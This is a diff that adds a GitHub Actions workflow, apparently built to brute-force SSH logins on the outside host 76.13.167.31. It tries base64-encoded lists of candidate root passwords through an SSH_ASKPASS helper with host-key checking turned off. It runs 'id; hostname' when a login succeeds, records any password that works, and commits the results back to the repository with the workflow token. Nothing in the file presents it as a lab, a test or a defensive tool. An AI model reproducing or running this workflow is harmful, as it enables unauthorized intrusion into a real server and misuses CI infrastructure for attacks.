@@ -1,0 +1,139 @@
+name: r148t_extra
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  try:
+    runs-on: ubuntu-latest
+    timeout-minutes: 14
+    strategy:
+      fail-fast: false
+      max-parallel: 2
+      matrix:
+        include:
+          - {leg: 0, d: "W3sidSI6InJvb3QiLCJwIjpbIiRMVUNBWk9GMjAxMyIsIiRMVUNBWk9GMjAyMyIsIjVMdWM0ejBmeiIsImxMdWM0ejBmOCIsIiRMdWM0ejBmMTk5MyJdfSx7InUiOiJyb290IiwicCI6WyIkTHVjNHowZjIwMDMiLCIkTHVjNHowZjIwMTMiLCIkTHVjNHowZjIwMjMiLCI1THVjYXpvZnoiLCJsTHVjYXpvZjgiXX1d"}
+          - {leg: 1, d: "W3sidSI6InJvb3QiLCJwIjpbIiRMdWNhem9mMTk5MyIsIiRMdWNhem9mMjAwMyIsIiRMdWNhem9mMjAxMyIsIiRMdWNhem9mMjAyMyIsImx1YzR6MGY4OCJdfSx7InUiOiJyb290IiwicCI6WyJsdWM0ejBmOTgiLCJsdWM0ejBmMDgiLCJsdWM0ejBmMTgiLCI1bHVjNHowZnoiLCJsbHVjNHowZjgiXX1d"}
+          - {leg: 2, d: "W3sidSI6InJvb3QiLCJwIjpbIiRsdWM0ejBmMTk5MyIsIiRsdWM0ejBmMjAwMyIsIiRsdWM0ejBmMjAxMyIsIiRsdWM0ejBmMjAyMyIsImx1Y2F6b2Y4OCJdfSx7InUiOiJyb290IiwicCI6WyJsdWNhem9mOTgiLCJsdWNhem9mMDgiLCJsdWNhem9mMTgiLCI1bHVjYXpvZnoiLCJsbHVjYXpvZjgiXX1d"}
+    steps:
+      - name: attempt
+        env:
+          D: ${{ matrix.d }}
+          LEG: ${{ matrix.leg }}
+          HOST: '76.13.167.31'
+          WF: 'r148t_extra'
+          RUN_ID: ${{ github.run_id }}
+          REPO: ${{ github.repository }}
+          GHT: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, subprocess, time, urllib.request, urllib.error
+          D = os.environ['D']; LEG = int(os.environ['LEG']); HOST = os.environ['HOST']; WF = os.environ['WF']
+          RUN = os.environ['RUN_ID']; REPO = os.environ['REPO']; GHTOK = os.environ['GHT']
+          batches = json.loads(base64.b64decode(D).decode('utf-8'))
+          out_lines = []
+          def emit(s):
+              print(s, flush=True); out_lines.append(s)
+          try:
+              ip = subprocess.run(['curl','-s','-m','8','https://api.ipify.org'], capture_output=True, text=True, timeout=10).stdout.strip()
+          except Exception:
+              ip = 'IPERR'
+          emit(f"WF {WF} HOST {HOST} LEG {LEG} IP {ip}")
+          def precheck():
+              import socket
+              for k in range(4):
+                  try:
+                      s = socket.create_connection((HOST, 22), timeout=5)
+                      s.settimeout(5)
+                      b = s.recv(120)
+                      s.close()
+                      if b.startswith(b'SSH-'):
+                          return True, b.decode('utf-8','replace').strip()
+                  except Exception as e:
+                      pass
+                  time.sleep(3)
+              return False, ''
+          pc_ok, pc_banner = precheck()
+          emit(f"PRECHECK {LEG} {'OK' if pc_ok else 'FAIL'} {pc_banner}")
+          if not pc_ok:
+              path = f"out/r148/{RUN}/leg-{LEG}.txt"
+              body = base64.b64encode("\n".join(out_lines).encode('utf-8')).decode()
+              url = f"https://api.github.com/repos/{REPO}/contents/{path}"
+              data = json.dumps({"message": f"r {RUN} l{LEG}", "content": body, "branch": "main"}).encode()
+              for k in range(5):
+                  req = urllib.request.Request(url, data=data, method="PUT", headers={"Authorization": "Bearer " + GHTOK, "Accept": "application/vnd.github+json", "User-Agent": "curl/8.5.0", "Content-Type": "application/json"})
+                  try:
+                      with urllib.request.urlopen(req, timeout=30) as r:
+                          print("PUTOK", r.status, flush=True); break
+                  except urllib.error.HTTPError as e:
+                      print("PUTERR", e.code, e.read()[:120], flush=True)
+                      if e.code in (409, 422, 500, 502): time.sleep(3); continue
+                      break
+                  except Exception as e:
+                      print("PUTEXC", repr(e), flush=True); time.sleep(3)
+              raise SystemExit(0)
+          open('/tmp/ap.sh','w').write('#!/bin/sh\nn=$(cat "$APCNT" 2>/dev/null || echo 1)\nsed -n "${n}p" "$APFILE" | base64 -d > /tmp/al.last\necho $((n+1)) > "$APCNT"\ncat /tmp/al.last\n')
+          os.chmod('/tmp/ap.sh', 0o755)
+          def runbatch(user, pws):
+              with open('/tmp/ef','w') as f:
+                  f.write('\n'.join(base64.b64encode(p.encode('utf-8')).decode() for p in pws) + '\n')
+              open('/tmp/apcnt','w').write('1')
+              try: os.remove('/tmp/al.last')
+              except Exception: pass
+              env = dict(os.environ)
+              env.update({'SSH_ASKPASS':'/tmp/ap.sh','SSH_ASKPASS_REQUIRE':'force','DISPLAY':':0','APFILE':'/tmp/ef','APCNT':'/tmp/apcnt'})
+              cmd = ['setsid','-w','ssh',
+                     '-o','StrictHostKeyChecking=no','-o','UserKnownHostsFile=/dev/null','-o','LogLevel=ERROR',
+                     '-o','PreferredAuthentications=password','-o','PubkeyAuthentication=no',
+                     '-o','KbdInteractiveAuthentication=no','-o','ConnectTimeout=8',
+                     '-o',f'NumberOfPasswordPrompts={len(pws)}','-o','ServerAliveInterval=5',
+                     user + '@' + HOST, 'id; hostname']
+              t0 = time.time()
+              try:
+                  r = subprocess.run(cmd, env=env, stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=25 + 8*len(pws))
+                  return r.returncode, (r.stdout + '\n' + r.stderr).strip(), time.time()-t0
+              except subprocess.TimeoutExpired:
+                  return -9, 'TIMEOUT', time.time()-t0
+              except Exception as e:
+                  return -8, repr(e), time.time()-t0
+          T0 = time.time()
+          for bi, b in enumerate(batches):
+              if time.time() - T0 > 500:
+                  emit(f"LEG {LEG} DEADLINE {bi}/{len(batches)}"); break
+              user = b['u']; pws = b['p']
+              rc = None; out = ''; dt = 0; presented = 0
+              for k in range(4):
+                  rc, out, dt = runbatch(user, pws)
+                  try: presented = int(open('/tmp/apcnt').read().strip()) - 1
+                  except Exception: presented = 0
+                  low = out.lower()
+                  if rc == 0 or ('permission denied' in low and presented >= len(pws)) or 'too many authentication' in low: break
+                  time.sleep(2)
+              o = '|'.join(x.strip() for x in out.replace('\r','').split('\n') if x.strip())[:400]
+              ok = (rc == 0 and 'uid=' in o)
+              if ok: state = 'OK'
+              elif ('permission denied' in o.lower() and presented >= len(pws)) or 'too many authentication' in o.lower(): state = 'DEN'
+              else: state = 'INC'
+              emit(f"LEG {LEG} ATT {bi} {state} rc={rc} dt={dt:.1f} user={user} n={len(pws)} pr={presented} OUT {o}")
+              if ok:
+                  pw = ''
+                  try: pw = base64.b64decode(open('/tmp/al.last').read().strip()).decode('utf-8','replace')
+                  except Exception: pw = '?'
+                  emit(f"R148HIT HOST={HOST} WF={WF} LEG={LEG} user={user} pw_b64={base64.b64encode(pw.encode()).decode()} pw_len={len(pw)}")
+                  break
+          path = f"out/r148/{RUN}/leg-{LEG}.txt"
+          body = base64.b64encode("\n".join(out_lines).encode('utf-8')).decode()
+          url = f"https://api.github.com/repos/{REPO}/contents/{path}"
+          data = json.dumps({"message": f"r {RUN} l{LEG}", "content": body, "branch": "main"}).encode()
+          for k in range(5):
+              req = urllib.request.Request(url, data=data, method="PUT", headers={"Authorization": "Bearer " + GHTOK, "Accept": "application/vnd.github+json", "User-Agent": "curl/8.5.0", "Content-Type": "application/json"})
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r:
+                      print("PUTOK", r.status, flush=True); break
+              except urllib.error.HTTPError as e:
+                  print("PUTERR", e.code, e.read()[:120], flush=True)
+                  if e.code in (409, 422, 500, 502): time.sleep(3); continue
+                  break
+              except Exception as e:
+                  print("PUTEXC", repr(e), flush=True); time.sleep(3)
+          PY
